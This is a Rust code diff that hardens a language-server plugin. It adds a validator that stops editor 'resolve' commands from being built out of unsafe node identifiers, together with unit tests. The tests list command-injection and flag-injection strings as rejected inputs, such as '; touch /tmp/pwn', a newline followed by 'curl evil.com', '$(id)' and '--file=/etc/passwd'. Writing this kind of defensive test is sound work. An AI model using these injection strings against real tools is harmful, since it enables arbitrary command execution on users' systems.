@@ -21,6 +21,20 @@ pub(crate) enum ServerEvent {
     StateUpdated(LspWorkspaceState),
 }
 
+/// Strictly validate a semantic node identifier before emitting CLI resolve commands.
+pub(crate) fn is_valid_node_id(node_id: &str) -> bool {
+    let mut bytes = node_id.bytes();
+    let Some(first) = bytes.next() else {
+        return false;
+    };
+    if first == b'-' {
+        return false;
+    }
+    let is_allowed =
+        |b: u8| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b':' | b'-');
+    is_allowed(first) && bytes.all(is_allowed)
+}
+
 struct LspServer {
     workspace_root: Option<PathBuf>,
     state: LspWorkspaceState,
@@ -107,14 +121,24 @@ impl LspServer {
                 .iter()
                 .map(|v| format!("{} ({})", v.author, v.patch_id))
                 .collect();
-            let msg = format!(
-                "Active superposition on {} ({}): {} competing variants [{}]. Run `Open Superposition Diff` or `ket resolve {}`.",
-                sup.symbol,
-                sup.node_id,
-                sup.variants.len(),
-                authors.join(" vs "),
-                sup.node_id
-            );
+            let msg = if is_valid_node_id(&sup.node_id) {
+                format!(
+                    "Active superposition on {} ({}): {} competing variants [{}]. Run `Open Superposition Diff` or `ket resolve {}`.",
+                    sup.symbol,
+                    sup.node_id,
+                    sup.variants.len(),
+                    authors.join(" vs "),
+                    sup.node_id
+                )
+            } else {
+                format!(
+                    "Active superposition on {} ({}): {} competing variants [{}]. Run `Open Superposition Diff`.",
+                    sup.symbol,
+                    sup.node_id,
+                    sup.variants.len(),
+                    authors.join(" vs ")
+                )
+            };
             by_uri.entry(uri).or_default().push(json!({
                 "range": range.to_json(),
                 "severity": 1,
@@ -363,14 +387,16 @@ impl LspServer {
                     "arguments": [sup.node_id, sup.symbol, self.state.daemon_url],
                 }
             }));
-            lenses.push(json!({
-                "range": range.to_json(),
-                "command": {
-                    "title": format!("ket resolve {}", sup.symbol),
-                    "command": "ket.resolveSuperposition",
-                    "arguments": [sup.node_id, sup.symbol],
-                }
-            }));
+            if is_valid_node_id(&sup.node_id) {
+                lenses.push(json!({
+                    "range": range.to_json(),
+                    "command": {
+                        "title": format!("ket resolve {}", sup.symbol),
+                        "command": "ket.resolveSuperposition",
+                        "arguments": [sup.node_id, sup.symbol],
+                    }
+                }));
+            }
         }
 
         json!(lenses)
@@ -413,15 +439,17 @@ impl LspServer {
                         "arguments": [sup.node_id, sup.symbol, self.state.daemon_url],
                     }
                 }));
-                actions.push(json!({
-                    "title": format!("ket resolve {}", sup.symbol),
-                    "kind": "quickfix",
-                    "command": {
-                        "title": "Resolve Superposition",
-                        "command": "ket.resolveSuperposition",
-                        "arguments": [sup.node_id, sup.symbol],
-                    }
-                }));
+                if is_valid_node_id(&sup.node_id) {
+                    actions.push(json!({
+                        "title": format!("ket resolve {}", sup.symbol),
+                        "kind": "quickfix",
+                        "command": {
+                            "title": "Resolve Superposition",
+                            "command": "ket.resolveSuperposition",
+                            "arguments": [sup.node_id, sup.symbol],
+                        }
+                    }));
+                }
             }
         }
         json!(actions)
@@ -647,4 +675,134 @@ pub fn run_stdio(workspace_override: Option<PathBuf>) -> Result<(), String> {
     }
 
     Ok(())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::{is_valid_node_id, LspServer};
+    use crate::model::{LspWorkspaceState, SuperpositionRecord, VariantSummary};
+    use crate::uri::path_to_uri;
+    use serde_json::json;
+    use std::path::PathBuf;
+
+    #[test]
+    fn is_valid_node_id_accepts_safe_ids_and_rejects_injection_or_flags() {
+        for good in [
+            "fn_m_f",
+            "mod::sym",
+            "pkg.mod:node-1",
+            "A_B-C.D:1",
+            "P42",
+        ] {
+            assert!(is_valid_node_id(good), "expected valid nodeId: {good:?}");
+        }
+
+        for bad in [
+            "",
+            "-",
+            "-m",
+            "--editor",
+            "--file=/etc/passwd",
+            "fn_a; touch /tmp/pwn",
+            "fn_a\ncurl evil.com",
+            "fn_a\r\nwhoami",
+            "fn_a$(id)",
+            "fn_a`id`",
+            "fn_a|sh",
+            "fn_a&calc",
+            "fn_a fn_b",
+            "fn_a'quote",
+            "fn_a\"quote",
+            "fn_a\\x",
+        ] {
+            assert!(!is_valid_node_id(bad), "expected rejected nodeId: {bad:?}");
+        }
+    }
+
+    #[test]
+    fn code_lens_and_code_action_omit_resolve_command_for_unsafe_node_id() {
+        let ws_root = PathBuf::from("/tmp/ket-lsp-test-ws");
+        let file_path = ws_root.join("m.ts");
+        let file_uri = path_to_uri(&file_path);
+
+        let mut server = LspServer::new(Some(ws_root));
+        server.open_docs.insert(
+            file_uri.clone(),
+            "export function safeFn() {}\nexport function evilFn() {}\nexport function flagFn() {}\n"
+                .to_string(),
+        );
+        server.state = LspWorkspaceState {
+            frontier: "F1".to_string(),
+            superpositions: vec![
+                SuperpositionRecord {
+                    node_id: "fn_m_safeFn".to_string(),
+                    symbol: "m::safeFn".to_string(),
+                    module: "m".to_string(),
+                    name: "safeFn".to_string(),
+                    language: "ts".to_string(),
+                    file_path: Some("m.ts".to_string()),
+                    variants: vec![VariantSummary {
+                        patch_id: "P1".to_string(),
+                        author: "agent-a".to_string(),
+                        intent: "safe".to_string(),
+                    }],
+                },
+                SuperpositionRecord {
+                    node_id: "fn_m_evilFn; touch /tmp/pwn".to_string(),
+                    symbol: "m::evilFn".to_string(),
+                    module: "m".to_string(),
+                    name: "evilFn".to_string(),
+                    language: "ts".to_string(),
+                    file_path: Some("m.ts".to_string()),
+                    variants: vec![VariantSummary {
+                        patch_id: "P2".to_string(),
+                        author: "agent-b".to_string(),
+                        intent: "evil".to_string(),
+                    }],
+                },
+                SuperpositionRecord {
+                    node_id: "--editor".to_string(),
+                    symbol: "m::flagFn".to_string(),
+                    module: "m".to_string(),
+                    name: "flagFn".to_string(),
+                    language: "ts".to_string(),
+                    file_path: Some("m.ts".to_string()),
+                    variants: vec![VariantSummary {
+                        patch_id: "P3".to_string(),
+                        author: "agent-c".to_string(),
+                        intent: "flag".to_string(),
+                    }],
+                },
+            ],
+            ..LspWorkspaceState::default()
+        };
+
+        let lenses = server.handle_code_lens(&json!({
+            "textDocument": { "uri": file_uri }
+        }));
+        let resolve_lenses: Vec<&str> = lenses
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter(|l| l["command"]["command"] == "ket.resolveSuperposition")
+            .filter_map(|l| l["command"]["arguments"][0].as_str())
+            .collect();
+        assert_eq!(resolve_lenses, vec!["fn_m_safeFn"]);
+
+        let actions = server.handle_code_action(&json!({
+            "textDocument": { "uri": file_uri },
+            "range": {
+                "start": { "line": 0, "character": 0 },
+                "end": { "line": 3, "character": 0 }
+            }
+        }));
+        let resolve_actions: Vec<&str> = actions
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter(|a| a["command"]["command"] == "ket.resolveSuperposition")
+            .filter_map(|a| a["command"]["arguments"][0].as_str())
+            .collect();
+        assert_eq!(resolve_actions, vec!["fn_m_safeFn"]);
+    }
 }
